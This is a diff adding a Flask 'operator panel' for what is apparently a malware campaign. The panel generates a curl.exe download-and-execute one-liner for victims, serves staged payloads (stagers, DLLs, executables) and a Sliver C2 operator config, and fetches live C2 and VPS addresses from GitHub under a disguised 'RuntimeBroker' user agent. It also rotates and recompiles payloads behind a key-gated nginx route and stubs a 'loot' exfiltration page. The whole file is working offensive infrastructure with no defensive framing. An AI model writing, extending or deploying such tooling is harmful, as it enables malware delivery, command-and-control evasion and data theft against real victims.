@@ -1,0 +1,295 @@
+#!/usr/bin/env python3
+"""
+app.py — RBH operator panel.
+
+A thin Flask app over the build/rotation tooling. Served behind nginx at
+/panel (X-Script-Name is honoured below so url_for stays correct), auth is a
+single admin password from config/campaign.conf.
+
+Pages:
+    /           dashboard — campaign card, one-liner, services, manifest,
+                GitHub-resolved values, rotate trigger + log
+    /builds     published build dirs + per-file downloads
+    /loot       placeholder (phase B — Firebase loot pipe)
+"""
+
+import functools
+import glob
+import hmac
+import os
+import re
+import secrets
+import subprocess
+import time
+import urllib.request
+from pathlib import Path
+
+from flask import (Flask, Response, abort, redirect, render_template,
+                   request, send_file, session, url_for)
+
+ROOT = Path(os.environ.get("RBH_ROOT", "/opt/rbh-builder"))
+CONF = ROOT / "config" / "campaign.conf"
+PAYLOAD = Path("/srv/payload")
+LOG = ROOT / "logs" / "last-rotate.log"
+ROTATE = ROOT / "tools" / "rotate.sh"
+PATTERN = re.compile(r"^rbh-[0-9]{8}-[0-9]{4}$")
+FILES = {"stage1.bin", "stage2.bin", "host.exe", "payload.dll", "stager.exe", "manifest.txt"}
+
+app = Flask(__name__)
+app.secret_key = (ROOT / "panel" / "secret.key").read_bytes().strip()
+
+
+class ScriptName:
+    """ Honour nginx's X-Script-Name so the panel can live under /panel.
+    Werkzeug derives routes from PATH_INFO, so both the prefix and the
+    rewritten path are set here rather than relying on SCRIPT_NAME alone. """
+
+    def __init__(self, wsgi):
+        self.wsgi = wsgi
+
+    def __call__(self, e, sr):
+        prefix = e.get("HTTP_X_SCRIPT_NAME", "").strip()
+        if prefix:
+            e["SCRIPT_NAME"] = prefix
+            path = e.get("PATH_INFO", "")
+            if path == prefix:
+                path = "/"
+            elif path.startswith(prefix + "/"):
+                path = path[len(prefix):]
+            e["PATH_INFO"] = path
+        return self.wsgi(e, sr)
+
+
+app.wsgi_app = ScriptName(app.wsgi_app)
+
+
+# --- helpers -----------------------------------------------------------------
+
+def conf() -> dict:
+    out = {}
+    for line in CONF.read_text().splitlines():
+        line = line.strip()
+        if line and not line.startswith("#") and "=" in line:
+            k, _, v = line.partition("=")
+            out[k.strip()] = v.strip()
+    return out
+
+
+def run(cmd, **kw):
+    return subprocess.run(cmd, shell=isinstance(cmd, str), capture_output=True,
+                          text=True, **kw)
+
+
+def active(unit: str) -> str:
+    r = run(["systemctl", "is-active", unit])
+    return r.stdout.strip()
+
+
+def manifest() -> dict:
+    path = PAYLOAD / "manifest.txt"
+    if not path.is_file():
+        return {}
+    out = {}
+    for line in path.read_text().splitlines():
+        if "=" in line:
+            k, _, v = line.partition("=")
+            out[k.strip()] = v.strip()
+    return out
+
+
+def builds() -> list:
+    out = []
+    for d in sorted(glob.glob(str(PAYLOAD / "rbh-*")), reverse=True):
+        name = os.path.basename(d)
+        if not PATTERN.fullmatch(name):
+            continue
+        files = [(f, (Path(d) / f).stat().st_size) for f in sorted(os.listdir(d))
+                 if f in FILES and (Path(d) / f).is_file()]
+        out.append({"name": name, "mtime": os.path.getmtime(d), "files": files,
+                    "when": time.strftime("%Y-%m-%d %H:%M UTC", time.gmtime(os.path.getmtime(d))),
+                    "total": sum(s for _, s in files)})
+    return out
+
+
+def github_values() -> dict:
+    """Live values from GitHub — the IPs/domains the chain actually resolves."""
+    c = conf()
+    repo, pat = c.get("GITHUB_REPO", ""), c.get("GITHUB_PAT", "")
+    out = {"vps": {}, "c2": {}, "error": ""}
+    if not repo or not pat:
+        out["error"] = "GITHUB_REPO / GITHUB_PAT not set in campaign.conf"
+        return out
+    try:
+        for tag, fname in (("vps", c.get("GITHUB_FILE_VPS", "vps.txt")),
+                           ("c2", c.get("GITHUB_FILE_C2", "c2.txt"))):
+            req = urllib.request.Request(
+                f"https://api.github.com/repos/{repo}/contents/{fname}?ref=main",
+                headers={"Authorization": f"Bearer {pat}",
+                         "Accept": "application/vnd.github.raw",
+                         "User-Agent": "RuntimeBroker"})
+            body = urllib.request.urlopen(req, timeout=10).read().decode("utf-8", "replace")
+            for line in body.splitlines():
+                line = line.strip()
+                if line and not line.startswith("#") and "=" in line:
+                    k, _, v = line.partition("=")
+                    out[tag][k.strip()] = v.strip()
+    except Exception as exc:  # noqa: BLE001 — the panel shows failures inline
+        out["error"] = str(exc)
+    return out
+
+
+def login_required(fn):
+    @functools.wraps(fn)
+    def wrapper(*a, **kw):
+        if not session.get("auth"):
+            return redirect(url_for("login"))
+        return fn(*a, **kw)
+    return wrapper
+
+
+def opcfg_path() -> str:
+    cfgs = sorted(glob.glob("/root/.sliver/configs/*.cfg"), key=os.path.getmtime)
+    return cfgs[-1] if cfgs else ""
+
+
+def log_tail(path: Path, lines: int = 80) -> str:
+    if not path.is_file():
+        return ""
+    data = path.read_text(errors="replace").splitlines()
+    return "\n".join(data[-lines:])
+
+
+def journal_tail(unit: str, lines: int = 80) -> str:
+    r = run(["journalctl", "-u", unit, "-n", str(lines), "--no-pager", "-o", "cat"])
+    return r.stdout.strip()
+
+
+# --- routes ------------------------------------------------------------------
+
+@app.route("/login", methods=["GET", "POST"])
+def login():
+    if request.method == "POST":
+        password = conf().get("PANEL_PASSWORD", "")
+        given = request.form.get("password", "")
+        if password and hmac.compare_digest(password, given):
+            session.clear()
+            session["auth"] = secrets.token_hex(16)
+            return redirect(url_for("dashboard"))
+        import time as _t
+        _t.sleep(1)  # fail closed, slow the brute force
+    return render_template("login.html")
+
+
+@app.route("/logout")
+def logout():
+    session.clear()
+    return redirect(url_for("login"))
+
+
+@app.route("/")
+@login_required
+def dashboard():
+    c = conf()
+    m = manifest()
+    launch = m.get("launch", "")
+    base = c.get("BASE_URL", "")
+    key = c.get("KEY", "")
+    one_liner = (f'curl.exe -sL -H "X-RBH-Key: {key}" {base}/s '
+                 f'-o "%TEMP%\\s.exe" && "%TEMP%\\s.exe" --rbh-run={launch}')
+    last_log = LOG.read_text(errors="replace") if LOG.is_file() else journal_tail("rbh-rotate")
+    return render_template("dashboard.html", c=c, m=m, launch=launch,
+                           one_liner=one_liner, services={
+                               "nginx": active("nginx"),
+                               "sliver": active("sliver"),
+                               "rotation": active("rbh-rotate.timer"),
+                           }, github=github_values(), last_log=last_log)
+
+
+@app.route("/builds")
+@login_required
+def builds_page():
+    return render_template("builds.html", builds=builds())
+
+
+@app.route("/builds/<name>/download/<fname>")
+@login_required
+def download(name, fname):
+    if not PATTERN.fullmatch(name) or fname not in FILES:
+        abort(404)
+    path = PAYLOAD / name / fname
+    if not path.is_file():
+        abort(404)
+    return send_file(path, as_attachment=True)
+
+
+@app.route("/opcfg")
+@login_required
+def opcfg():
+    path = opcfg_path()
+    if not path:
+        abort(404)
+    return send_file(path, as_attachment=True)
+
+
+@app.route("/rotate", methods=["POST"])
+@login_required
+def rotate():
+    # Synchronous: a full cycle is a couple of minutes (compile included).
+    r = run(["bash", str(ROTATE)], cwd=str(ROOT), timeout=1800)
+    LOG.parent.mkdir(parents=True, exist_ok=True)
+    LOG.write_text((r.stdout or "") + (r.stderr or ""), errors="replace")
+    return redirect(url_for("dashboard"))
+
+
+@app.route("/settings", methods=["POST"])
+@login_required
+def settings():
+    """Update campaign values (the baked fallbacks follow on the next rotate).
+    A new pull key also re-renders the nginx gate — the artifact routes only
+    serve requests carrying the key, so both sides must move together."""
+    updates = {k: v.strip() for k, v in (
+        ("BASE_URL", request.form.get("base_url")),
+        ("KEY", request.form.get("key")),
+        ("PANEL_PASSWORD", request.form.get("panel_password")),
+    ) if v and v.strip()}
+    if updates:
+        lines = CONF.read_text().splitlines()
+        out, seen = [], set()
+        for line in lines:
+            key = line.strip().partition("=")[0].strip()
+            if key in updates:
+                out.append(f"{key}={updates[key]}")
+                seen.add(key)
+            else:
+                out.append(line)
+        for key, value in updates.items():
+            if key not in seen:
+                out.append(f"{key}={value}")
+        CONF.write_text("\n".join(out) + "\n")
+
+        if "KEY" in updates or "PORT" in updates:
+            c = conf()
+            template = (ROOT / "nginx" / "rbh.conf").read_text()
+            rendered = (template.replace("RBH_CAMPAIGN_KEY_PLACEHOLDER", c.get("KEY", ""))
+                                .replace("RBH_PORT_PLACEHOLDER", c.get("PORT", "10013")))
+            site = Path("/etc/nginx/sites-available/rbh")
+            if site.parent.is_dir():
+                site.write_text(rendered)
+                run(["nginx", "-t"])
+                run(["systemctl", "reload", "nginx"])
+    return redirect(url_for("dashboard"))
+
+
+@app.route("/loot")
+@login_required
+def loot():
+    return render_template("loot.html")
+
+
+@app.errorhandler(404)
+def nf(_):
+    return Response("not found", status=404)
+
+
+if __name__ == "__main__":
+    app.run(host="127.0.0.1", port=8080)
